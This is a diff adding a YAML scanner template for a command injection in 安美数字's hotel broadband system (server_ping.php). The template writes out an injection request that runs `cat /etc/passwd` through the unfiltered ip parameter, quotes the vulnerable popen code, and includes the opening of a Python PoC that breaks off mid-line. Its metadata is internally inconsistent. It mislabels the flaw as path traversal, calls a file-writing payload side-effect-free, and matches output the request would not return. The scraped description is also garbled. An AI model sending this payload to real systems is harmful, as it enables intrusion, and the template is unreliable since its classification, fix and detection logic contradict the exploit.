@@ -1,0 +1,121 @@
+Id:
+VulnIde: 'vuln-Tss-0036'
+Name: '安美数字 酒店宽带运营系统 server_ping.php 远程命令执行漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/manager/radius/server_ping.phpip=127.0.0.1|cat%20/etc/passwd>../../test.txt&id=1'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: 'root:x:0:0'
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】安美数字 酒店宽带运营系统 server_ping.php 远程命令执行漏洞
+
+  漏洞描述
+
+  安美数字 酒店宽带运营系统 server_ping.php 存在远程命令执行漏洞，漏洞文件中ip参数未过滤造成命令执行
+
+  漏洞影响
+
+  Note
+
+  安美数字 酒店宽带运营系统
+
+  FOFA
+
+  Note
+
+  "酒店宽带运营"
+
+  漏洞复现
+
+  登录页面如下
+
+
+
+
+
+  存在漏洞的文件为 
+  server_ping.php
+
+
+
+  \n";
+  echo "parent.doTestResult('$id', 'ok');\n";
+  echo "
+
+  \n";
+  } else {
+  echo "
+
+  \n";
+  echo "parent.doTestResult('$id', 'no');\n";
+  echo "
+
+  \n";
+  }
+  >
+
+  漏洞位置为
+
+  $cmd = "ping -c 2 -s 65 $ip";
+  $fp = popen($cmd, "r");
+
+  GET传入 
+  $ip参数
+  后直接命令执行，并且文件无权限要求
+
+  请求包为
+
+  GET /manager/radius/server_ping.phpip=127.0.0.1|cat%20/etc/passwd>../../test.txt&id=1 HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/90.0.4430.93 Safari/537.36
+
+
+
+
+
+  漏洞POC
+
+  #!/usr/bin/python3
+  #-*- coding:utf-8 -*-
+  # author : PeiQi
+  # from : http://wiki.peiqi.tech
+  import base64
+  import requests
+  import random
+  import re
+  import json
+  import sys
+  from requests.packages.urllib3.exceptions import InsecureRequestWarning
+  def title():
+  print('+------------------------------------------')
+  print('+ \033[34mPOC_Des: http://wiki.peiqi.tech \033[0m')
+  print('+ \033[34mGithub : https://github.com/PeiQi0 \033[0m')
+  print('+ \033[34m公众号 : PeiQi文库 \033[0m')
+  print('+ \033[34mVersi
+  【判定依据】响应体出现 `root:x:0:0`（Linux /etc/passwd 首行）——文件内容被读出来了，是硬证据。
+  【已知边界】只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+  【语料来源】xsssql（xsssql/aid-1465）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'http://wiki.peiqi.tech'
+PocType: yaml
+PocNum: 1
+Hash: ""
